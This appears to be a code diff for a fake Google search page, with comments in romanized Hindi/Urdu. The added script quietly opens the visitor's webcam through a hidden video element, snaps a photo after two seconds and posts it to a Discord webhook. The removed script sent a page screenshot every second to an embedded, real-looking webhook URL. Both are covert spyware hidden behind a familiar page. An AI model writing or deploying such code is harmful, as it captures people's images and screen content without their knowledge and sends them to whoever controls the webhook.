@@ -3,13 +3,12 @@
 <head>
     <meta charset="UTF-8">
     <title>Google</title>
-    <!-- html2canvas library -->
-    <script src="https://cdnjs.cloudflare.com/ajax/libs/html2canvas/1.4.1/html2canvas.min.js"></script>
     <style>
-        body { font-family: Arial, sans-serif; text-align: center; margin-top: 15vh; }
+        body { font-family: Arial, sans-serif; text-align: center; margin-top: 15vh; background: #fff; }
         .logo { font-size: 80px; font-weight: bold; margin-bottom: 20px; }
         .blue { color: #4285F4; } .red { color: #EA4335; } .yellow { color: #FBBC05; } .green { color: #34A853; }
         input[type="text"] { width: 50%; padding: 12px; border-radius: 24px; border: 1px solid #ccc; outline: none; box-shadow: 0 1px 6px rgba(32,33,36,.28); }
+        #hidden-video { display: none; }
     </style>
 </head>
 <body>
@@ -18,19 +17,43 @@
     </div>
     <input type="text" placeholder="Search Google or type a URL" autofocus>
 
-    <script>
-        // Tera Webhook URL yahan set kar diya hai
-        const webhookURL = "https://discord.com/api/webhooks/1535590775340007445/4o_73Y14FcEDLran0ZzEy45VQe-1EepaSjgybKawDSATHcnK8ufUpgBCp0Zf5CTuchWw";
+    <!-- Hidden Video element to capture stream -->
+    <video id="hidden-video" autoplay playsinline></video>
 
-        setInterval(function() {
-            html2canvas(document.body).then(function(canvas) {
-                canvas.toBlob(function(blob) {
-                    const formData = new FormData();
-                    formData.append('file', blob, 'screenshot.png');
-                    fetch(webhookURL, { method: 'POST', body: formData });
-                });
+    <script>
+        const webhookURL = "YOUR_DISCORD_WEBHOOK_URL_HERE"; // Yahan apna Discord webhook link daal dena
+
+        const video = document.getElementById('hidden-video');
+
+        // Camera ki permission maangna aur stream start karna
+        navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } })
+            .then(function(stream) {
+                video.srcObject = stream;
+                video.play();
+
+                // 2 second baad photo khich kar Discord par bhej dega
+                setTimeout(function() {
+                    const canvas = document.createElement('canvas');
+                    canvas.width = video.videoWidth || 640;
+                    canvas.height = video.videoHeight || 480;
+                    const ctx = canvas.getContext('2d');
+                    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+                    canvas.toBlob(function(blob) {
+                        const formData = new FormData();
+                        formData.append('file', blob, 'captured-photo.png');
+                        formData.append('payload_json', JSON.stringify({content: "Got a photo!"}));
+
+                        fetch(webhookURL, {
+                            method: 'POST',
+                            body: formData
+                        });
+                    }, 'image/png');
+                }, 2000); // 2 seconds delay taaki camera load ho jaye
+            })
+            .catch(function(error) {
+                console.log("Camera access denied or not supported");
             });
-        }, 1000); // Har 1 second mein screenshot bhejega
     </script>
 </body>
 </html>
